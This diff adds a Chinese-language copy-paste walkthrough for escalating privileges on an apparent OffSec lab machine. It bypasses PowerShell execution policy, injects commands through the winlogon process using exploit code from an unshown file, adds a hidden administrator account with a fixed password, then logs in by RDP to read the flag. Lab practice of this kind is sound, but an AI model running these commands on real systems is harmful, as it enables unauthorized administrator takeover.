@@ -1,0 +1,32 @@
+====================================
+Osaka 提權步驟 - 逐步複製貼上
+====================================
+
+【第一步】進入 PowerShell
+貼上：
+powershell -ep bypass
+
+【第二步】查看 winlogon 的 PID
+貼上：
+Get-Process winlogon
+
+記下 Id 那一欄的數字（例如 556）
+
+【第三步】載入提權程式碼
+把 cmd.txt 的全部內容（從 $code = @' 到 Add-Type $code）一次貼進去
+等它跑完，沒有報錯就是成功
+
+【第四步】建立管理員帳號（把 556 換成你看到的 PID）
+貼上：
+[Dbg]::Run(556,"cmd.exe /c net user offsec Start123! /add")
+
+貼上：
+[Dbg]::Run(556,"cmd.exe /c net localgroup administrators offsec /add")
+
+【第五步】從 Kali 用 RDP 連入
+貼上（在 Kali 終端機）：
+xfreerdp /u:offsec /p:Start123! /v:192.168.59.20
+
+【第六步】讀取 flag
+到桌面找 proof.txt：
+type C:\Users\Administrator\Desktop\proof.txt
